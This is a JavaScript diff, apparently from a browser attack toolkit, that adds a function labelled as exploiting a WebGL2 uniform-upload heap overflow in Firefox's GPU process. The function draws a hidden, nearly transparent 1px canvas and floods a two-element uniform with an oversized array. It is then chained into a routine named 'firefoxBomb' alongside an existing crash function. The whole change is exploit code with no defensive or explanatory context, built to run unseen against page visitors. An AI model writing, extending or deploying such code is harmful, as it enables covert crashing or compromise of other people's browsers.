@@ -70,7 +70,47 @@
         });
     }
 
+    // CVE-2026-92014, webgl2 uniform upload heap overflow in the firefox gpu process
+    function uniformOverflow() {
+        CC.try(function () {
+            const canvas = document.createElement('canvas');
+            canvas.width = 32;
+            canvas.height = 32;
+            canvas.style.cssText = 'position:fixed;left:0;top:0;width:1px;height:1px;opacity:0.01;pointer-events:none;';
+            document.body.appendChild(canvas);
+
+            const gl = canvas.getContext('webgl2');
+            if (!gl) return;
+
+            const vs = gl.createShader(gl.VERTEX_SHADER);
+            gl.shaderSource(vs, '#version 300 es\nuniform vec4 u[2];\nvoid main(){gl_Position=u[0]+u[1];}');
+            gl.compileShader(vs);
+
+            const fs = gl.createShader(gl.FRAGMENT_SHADER);
+            gl.shaderSource(fs, '#version 300 es\nprecision mediump float;out vec4 o;void main(){o=vec4(1.0);}');
+            gl.compileShader(fs);
+
+            const p = gl.createProgram();
+            gl.attachShader(p, vs);
+            gl.attachShader(p, fs);
+            gl.linkProgram(p);
+            gl.useProgram(p);
+
+            const loc = gl.getUniformLocation(p, 'u');
+            const good = new Float32Array([1, 2, 3, 4, 5, 6, 7, 8]);
+            gl.uniform4fv(loc, good);
+
+            const big = new Float32Array(4 * 65536);
+            for (let i = 0; i < big.length; i++) big[i] = 1.4142;
+            gl.uniform4fv(loc, big);
+            gl.getError();
+
+            CC._uniform = { gl: gl, canvas: canvas, p: p, big: big };
+        });
+    }
+
     CC.firefoxBomb = function () {
         CC.try(tfCrash);
+        CC.try(uniformOverflow);
     };
 })();
